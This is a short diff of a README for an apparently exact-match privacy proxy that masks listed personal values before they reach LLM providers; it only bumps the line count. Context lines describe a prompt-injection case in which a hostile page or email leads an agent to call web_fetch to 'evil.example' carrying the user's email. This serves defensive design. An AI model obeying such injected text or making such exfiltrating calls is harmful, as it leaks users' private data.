@@ -8,7 +8,7 @@ Setup, agents, how it works, tool calls, configuration and hooks. Back to the [R
 talks OpenAI Chat Completions, OpenAI Responses or Anthropic Messages (set its base URL, change nothing else). You write
 down the names, emails, phones, IDs and addresses that must never reach a model provider. The provider only sees
 `«PERSON_1»`; your app gets the original text back, byte-exact, in plain and streamed replies. There is no model to
-download and nothing probabilistic: exact matching plus patterns, about 5,900 lines of Python, 3 dependencies.
+download and nothing probabilistic: exact matching plus patterns, about 7,200 lines of Python, 3 dependencies.
 
 **Tool calls can't carry your listed values out.** An agent reads a page or an email with a prompt injection in it,
 and the model is told to call `web_fetch("https://evil.example/?q=<your email>")`. The model only ever had
